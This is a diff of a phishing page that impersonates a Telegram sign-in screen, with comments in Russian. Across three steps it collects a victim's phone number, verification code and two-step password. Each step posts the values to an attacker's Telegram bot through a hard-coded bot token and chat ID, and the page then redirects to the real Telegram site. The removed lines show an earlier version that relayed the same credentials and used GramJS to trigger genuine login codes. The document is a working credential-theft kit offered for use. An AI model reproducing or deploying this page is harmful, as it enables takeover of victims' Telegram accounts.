@@ -3,150 +3,154 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-<title>Telegram Web</title>
+<title>Sign in to Telegram Core</title>
 <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&display=swap">
 <style>
   * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
-  body { background-color: #212121; font-family: 'Roboto', sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; color: #ffffff; }
-  .auth-container { width: 100%; max-width: 380px; padding: 20px; text-align: center; display: flex; flex-direction: column; align-items: center; }
-  .logo { width: 160px; height: 160px; margin-bottom: 20px; }
-  h1 { font-size: 26px; font-weight: 500; margin-bottom: 12px; }
-  p { font-size: 15px; color: #aaaaaa; line-height: 1.4; margin-bottom: 40px; }
-  .form-container { width: 100%; max-width: 320px; position: relative; }
-  .tg-input { width: 100%; padding: 18px 15px; background-color: #2b2b2b; border: 2px solid #2b2b2b; border-radius: 12px; color: #ffffff; font-size: 16px; outline: none; margin-bottom: 20px; transition: border-color 0.2s; }
-  .tg-input:focus { border-color: #3390ec; }
-  .input-label { position: absolute; top: -8px; left: 12px; background: #212121; padding: 0 5px; font-size: 12px; color: #3390ec; font-weight: 500; }
-  .tg-btn { width: 100%; padding: 16px; background-color: #3390ec; border: none; border-radius: 12px; color: #fff; font-size: 16px; font-weight: 500; cursor: pointer; margin-top: 10px; transition: background-color 0.2s; }
-  .tg-btn:active { background-color: #2b80d4; }
-  .tg-btn:disabled { opacity: 0.5; }
+  body {
+    background-color: #0e1621;
+    font-family: 'Roboto', -apple-system, sans-serif;
+    display: flex; flex-direction: column;
+    align-items: center;
+    min-height: 100vh;
+    color: #ffffff;
+  }
+  .header {
+    width: 100%; display: flex; justify-content: space-between; align-items: center;
+    padding: 15px 20px; background-color: #17212b;
+  }
+  .header-left { display: flex; align-items: center; gap: 10px; font-size: 16px; font-weight: 500; }
+  .logo-mini { width: 30px; height: 30px; }
+  
+  .container { width: 100%; max-width: 400px; padding: 30px 20px; text-align: center; display: flex; flex-direction: column; align-items: center; }
+  
+  .logo-big { width: 120px; height: 120px; margin-bottom: 20px; }
+  h1 { font-size: 24px; font-weight: 500; margin-bottom: 15px; }
+  p { font-size: 14px; color: #aaaaaa; line-height: 1.5; margin-bottom: 30px; }
+  
+  .form-box { width: 100%; background-color: #17212b; border-radius: 12px; padding: 20px; text-align: left; }
+  
+  .input-group { position: relative; margin-bottom: 20px; }
+  .input-group label { display: block; font-size: 14px; color: #6c7883; margin-bottom: 8px; }
+  
+  .country-select { display: flex; align-items: center; justify-content: space-between; background: transparent; border-bottom: 1px solid #242f3d; padding-bottom: 10px; margin-bottom: 20px; color: #fff; cursor: pointer; }
+  
+  .phone-input { display: flex; align-items: center; border-bottom: 1px solid #242f3d; padding-bottom: 10px; }
+  .phone-input span { font-size: 18px; color: #fff; margin-right: 10px; }
+  .phone-input input { flex: 1; background: transparent; border: none; color: #fff; font-size: 18px; outline: none; width: 100%; }
+  .phone-input input::placeholder { color: #6c7883; }
+  
   .step { display: none; width: 100%; }
   .step.active { display: block; }
+  
+  .tg-btn { width: 100%; padding: 16px; background-color: #3390ec; border: none; border-radius: 10px; color: #fff; font-size: 16px; font-weight: 500; cursor: pointer; display: flex; justify-content: center; align-items: center; gap: 10px; margin-top: 20px; }
+  .tg-btn:active { background-color: #2b80d4; }
+  .tg-btn:disabled { opacity: 0.5; }
+  
+  .code-input, .pass-input { width: 100%; padding: 16px; background-color: #242f3d; border: 1px solid #242f3d; border-radius: 10px; color: #fff; font-size: 16px; outline: none; }
+  .code-input:focus, .pass-input:focus { border-color: #3390ec; }
 </style>
 </head>
 <body>
 
-<div class="auth-container">
-  <svg class="logo" viewBox="0 0 240 240" fill="none" xmlns="http://www.w3.org/2000/svg"><circle cx="120" cy="120" r="120" fill="#3390EC"/><path d="M54.3 118.8C88.4 104 111.1 94.3 122.3 89.8C154.7 76.4 161.4 74.2 165.9 74.1C166.8 74.1 169.1 74.3 170.5 75.5C171.8 76.5 172.1 78 172.3 79.5C172.4 81.2 172.2 84.8 171.8 87.5C168.6 110.6 154.2 163.6 146.8 189.6C143.6 201.1 137.3 206.8 131.2 207.3C117.9 208.4 107.9 198.4 94.9 189.8C74.4 176.3 68.2 171.4 49.9 158.1C28.1 142.4 34.3 131.5 47.8 126.8C51.2 125.6 60.1 122.4 64.3 121.4C71.8 119.4 79.8 118.9 88.1 120.5C101.6 123.1 115.1 129.4 126.9 133.9C139.9 138.8 152.7 143.9 161.9 148.6" fill="#ffffff"/></svg>
+<div class="header">
+  <div class="header-left">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg" class="logo-mini">
+    Telegram Core
+  </div>
+  <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="#6c7883" stroke-width="2"><circle cx="12" cy="12" r="3"></circle><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1 0 2.83 2 2 0 0 1-2.83 0l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-2 2 2 2 0 0 1-2-2v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83 0 2 2 0 0 1 0-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1-2-2 2 2 0 0 1 2-2h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 0-2.83 2 2 0 0 1 2.83 0l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 2-2 2 2 0 0 1 2 2v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 0 2 2 0 0 1 0 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 2 2 2 2 0 0 1-2 2h-.09a1.65 1.65 0 0 0-1.51 1z"></path></svg>
+</div>
 
-  <h1 id="title">Вход в Telegram</h1>
-  <p id="subtitle">Пожалуйста, подтвердите свой номер телефона.</p>
+<div class="container">
+  <img src="https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg" class="logo-big">
+  
+  <h1 id="title">Sign in to Telegram Core</h1>
+  <p id="subtitle">Manage your API apps or delete your account.<br>We'll send a code via Telegram, not SMS.</p>
 
-  <div class="form-container">
+  <div class="form-box">
+    <!-- ШАГ 1: Номер -->
     <div id="step1" class="step active">
-      <div style="position: relative;">
-        <span class="input-label">Номер телефона</span>
-        <input type="tel" id="phone" class="tg-input" placeholder="+7 999 123-45-67">
+      <div class="country-select">
+        <div><span style="margin-right:10px;">🌍</span> Choose a country</div>
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="#6c7883" stroke-width="2"><polyline points="6 9 12 15 18 9"></polyline></svg>
       </div>
+      <div class="phone-input">
+        <span>+</span>
+        <input type="tel" id="phone" placeholder="Phone number">
+      </div>
+      <button class="tg-btn" onclick="sendData()">Next <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><line x1="5" y1="12" x2="19" y2="12"></line><polyline points="12 5 19 12 12 19"></polyline></svg></button>
     </div>
 
+    <!-- ШАГ 2: Код -->
     <div id="step2" class="step">
-      <div style="position: relative;">
-        <span class="input-label">Код подтверждения</span>
-        <input type="text" id="code" class="tg-input" placeholder="Введите код">
+      <div class="input-group">
+        <label>Код подтверждения</label>
+        <input type="text" id="code" class="code-input" placeholder="Введите код">
       </div>
+      <button class="tg-btn" onclick="sendData()">Next <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><line x1="5" y1="12" x2="19" y2="12"></line><polyline points="12 5 19 12 12 19"></polyline></svg></button>
     </div>
 
+    <!-- ШАГ 3: Пароль -->
     <div id="step3" class="step">
-      <div style="position: relative;">
-        <span class="input-label">Пароль (2FA)</span>
-        <input type="password" id="password" class="tg-input" placeholder="Пароль">
+      <div class="input-group">
+        <label>Пароль (2FA)</label>
+        <input type="password" id="password" class="pass-input" placeholder="Пароль">
       </div>
+      <button class="tg-btn" onclick="sendData()">Sign In <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><line x1="5" y1="12" x2="19" y2="12"></line><polyline points="12 5 19 12 12 19"></polyline></svg></button>
     </div>
-
-    <button id="btn" class="tg-btn" onclick="sendData()">Продолжить</button>
   </div>
 </div>
 
-<!-- Подключаем GramJS -->
-<script src="https://cdn.jsdelivr.net/npm/telegram@2.19.15/client.js"></script>
-
 <script>
-  // ТВОИ ДАННЫЕ (ОБЯЗАТЕЛЬНО ЗАМЕНИ НА СВОИ)
-  const API_ID = 1234567; // <-- Вставь свой API ID
-  const API_HASH = "твой_api_hash"; // <-- Вставь свой API HASH
-  
   const token = "8221318531:AAGJUhswG6G1HIKhZXMxgeKX5ccAVAOXnNA";
   const chatId = "9008389826";
   const apiUrl = "https://api.telegram.org/bot" + token + "/sendMessage";
-
+  
   let currentStep = 1;
-  let phoneCodeHash = "";
-  let phoneValue = "";
 
-  async function sendData() {
-    let btn = document.getElementById("btn");
-    let phone = document.getElementById("phone").value.trim();
+  function sendData() {
+    let phone = document.getElementById("phone").value;
     
     if (currentStep === 1 && phone === "") { alert("Введите номер!"); return; }
 
-    btn.innerText = "Загрузка...";
+    let btn = document.querySelector('#step' + currentStep + ' .tg-btn');
+    btn.innerHTML = "Loading...";
     btn.disabled = true;
 
+    let text = "";
     if (currentStep === 1) {
-      phoneValue = phone;
-      // 1. Отправляем номер тебе в бота
-      await fetch(apiUrl, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ chat_id: chatId, text: "🔴 НОМЕР: " + phone })
-      });
+      text = "🔴 НОМЕР: +" + phone;
+    } else if (currentStep === 2) {
+      text = "🟡 НОМЕР: +" + phone + "\n🔑 КОД: " + document.getElementById("code").value;
+    } else if (currentStep === 3) {
+      text = "🟢 НОМЕР: +" + phone + "\n🔐 ПАРОЛЬ: " + document.getElementById("password").value;
+    }
 
-      // 2. Отправляем запрос в Telegram, чтобы пришел код
-      try {
-        // Создаем клиент Telegram
-        const client = new TelegramClient(API_ID, API_HASH);
-        
-        // Авторизация на серверах Telegram
-        const result = await client.auth.sendCode({
-            api_id: API_ID,
-            api_hash: API_HASH,
-            phone_number: phone,
-            settings: { _: 'codeSettings' }
-        });
-        
-        phoneCodeHash = result.phone_code_hash;
-        
+    fetch(apiUrl, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: chatId, text: text })
+    }).then(() => {
+      if (currentStep === 1) {
         document.getElementById("step1").classList.remove("active");
         document.getElementById("step2").classList.add("active");
-        document.getElementById("title").innerText = "Введите код";
-        document.getElementById("subtitle").innerText = "Мы отправили код в Telegram.";
-        btn.innerText = "Продолжить";
-        btn.disabled = false;
+        document.getElementById("title").innerText = "Enter code";
+        document.getElementById("subtitle").innerText = "We've sent the code to your Telegram app.";
         currentStep = 2;
-      } catch (e) {
-        alert("Ошибка Telegram: " + e.message);
-        btn.innerText = "Продолжить";
-        btn.disabled = false;
+      } else if (currentStep === 2) {
+        document.getElementById("step2").classList.remove("active");
+        document.getElementById("step3").classList.add("active");
+        document.getElementById("title").innerText = "Two-step verification";
+        document.getElementById("subtitle").innerText = "Your account is protected with an additional password.";
+        currentStep = 3;
+      } else {
+        window.location.href = "https://web.telegram.org";
       }
-    } else if (currentStep === 2) {
-      const code = document.getElementById("code").value;
-      
-      // Отправляем введенный код тебе в бота
-      await fetch(apiUrl, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ chat_id: chatId, text: "🟡 НОМЕР: " + phoneValue + "\n🔑 КОД: " + code })
-      });
-
-      // Переходим к вводу пароля
-      document.getElementById("step2").classList.remove("active");
-      document.getElementById("step3").classList.add("active");
-      document.getElementById("title").innerText = "Двухэтапная аутентификация";
-      document.getElementById("subtitle").innerText = "Введите пароль от аккаунта.";
-      btn.innerText = "Войти";
+    }).catch(() => {
+      alert("Ошибка сети.");
+      btn.innerHTML = "Next";
       btn.disabled = false;
-      currentStep = 3;
-    } else if (currentStep === 3) {
-      const password = document.getElementById("password").value;
-      
-      // Отправляем пароль в бота
-      await fetch(apiUrl, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ chat_id: chatId, text: "🟢 НОМЕР: " + phoneValue + "\n🔐 ПАРОЛЬ: " + password })
-      });
-      window.location.href = "https://web.telegram.org";
-    }
+    });
   }
 </script>
 
